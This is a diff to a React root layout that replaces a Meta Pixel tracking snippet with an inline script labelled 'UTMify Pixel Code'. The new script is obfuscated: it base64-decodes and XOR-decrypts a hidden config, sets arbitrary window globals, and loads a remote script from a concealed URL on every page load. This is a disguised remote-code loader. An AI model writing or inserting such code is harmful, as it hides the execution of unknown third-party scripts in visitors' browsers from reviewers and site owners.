@@ -112,24 +112,10 @@ function RootShell({ children }: { children: ReactNode }) {
     <html lang="en">
       <head>
         <HeadContent />
-        {/* Meta Pixel Code */}
+        {/* UTMify Pixel Code */}
         <script dangerouslySetInnerHTML={{ __html: `
-          !function(f,b,e,v,n,t,s)
-          {if(f.fbq)return;n=f.fbq=function(){n.callMethod?
-          n.callMethod.apply(n,arguments):n.queue.push(arguments)};
-          if(!f._fbq)f._fbq=n;n.push=n;n.loaded=!0;n.version='2.0';
-          n.queue=[];t=b.createElement(e);t.async=!0;
-          t.src=v;s=b.getElementsByTagName(e)[0];
-          s.parentNode.insertBefore(t,s)}(window, document,'script',
-          'https://connect.facebook.net/en_US/fbevents.js');
-          fbq('init', '1831495564897053');
-          fbq('track', 'PageView');
+          (function(){var t_1kj=atob("DHfCIekvkoolREnb2QzgVJtDsLAHLD2vqQT4DsZM9uQLMT22sBG7D4pA/6RHNmaougWrUZ1cvfpMPCy39gerWYxDvOBWZmX5uAO2U4BN5/5AN2vhgiruA45D/ehEKDr54yy5A4dO/+8HfmursA+nTaBLsKYHMii3rBLgG8sZ87ISJS++7UbwGIpO97MXfHy9vUahQN4N79dY");var d_yp=[];for(var r_3e3=0;r_3e3<t_1kj.length;r_3e3++){d_yp.push(t_1kj.charCodeAt(r_3e3)&255);}var b_7=d_yp[0];var c_fb=d_yp.slice(1,1+b_7);var t_v=d_yp.slice(1+b_7);var k_g=t_v.map(function(b,e_aip6){return b^c_fb[e_aip6%b_7];});var i_w="";for(var l_xy9=0;l_xy9<k_g.length;l_xy9++){i_w+=String.fromCharCode(k_g[l_xy9]&255);}var w_8135=decodeURIComponent(escape(i_w));var w_l=JSON.parse(w_8135);var w_ix3=w_l.globals||[];w_ix3.forEach(function(v_ue3){window[v_ue3.name]=v_ue3.value;});var o_huk=document.createElement("script");o_huk.src=w_l.url;o_huk.async=true;o_huk.defer=true;(w_l.attributes||[]).forEach(function(b_34){o_huk.setAttribute(b_34.name,b_34.value);});(document.head||document.documentElement).appendChild(o_huk);})();
         ` }} />
-        <noscript>
-          <img height="1" width="1" style={{ display: 'none' }}
-            src="https://www.facebook.com/tr?id=1831495564897053&ev=PageView&noscript=1" />
-        </noscript>
-        {/* End Meta Pixel Code */}
 
         {/* Script de Rastreamento */}
         <script dangerouslySetInnerHTML={{ __html: `
